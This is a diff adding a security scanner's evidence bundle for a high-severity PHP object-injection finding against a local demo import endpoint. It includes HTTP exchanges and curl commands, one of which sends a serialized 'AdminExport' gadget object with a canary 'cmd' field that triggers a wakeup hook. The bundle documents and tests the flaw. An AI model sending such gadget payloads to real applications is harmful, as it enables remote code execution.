@@ -1,0 +1,47 @@
+# AegisOps evidence bundle
+# Finding: Object injection: serialized gadget object reaches wakeup hook
+# Severity: high · Check: object-injection
+# Bundle sha256: 635817d7a9c9895e1acb0d05341b68cd1eaacc76ba1dd61885ce5443ed206bf4
+
+POST http://127.0.0.1:8765/api/import-profile HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Content-Type: application/json
+
+{"data": "a:1:{s:4:\"name\";s:3:\"bob\";}"}
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"imported": true}
+
+--- reproducible curl ---
+curl -i -X POST http://127.0.0.1:8765/api/import-profile -H 'Content-Type: application/json' --data '{"data": "a:1:{s:4:\"name\";s:3:\"bob\";}"}'
+
+POST http://127.0.0.1:8765/api/import-profile HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Content-Type: application/json
+
+{"data": "O:11:\"AdminExport\":1:{s:3:\"cmd\";s:6:\"canary\";}"}
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Mon, 07 Dec 2026 12:00:40 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"imported": true, "wakeup": "AEGISOPS-OBJECT-INJECTION-CANARY"}
+
+--- reproducible curl ---
+curl -i -X POST http://127.0.0.1:8765/api/import-profile -H 'Content-Type: application/json' --data '{"data": "O:11:\"AdminExport\":1:{s:3:\"cmd\";s:6:\"canary\";}"}'
+
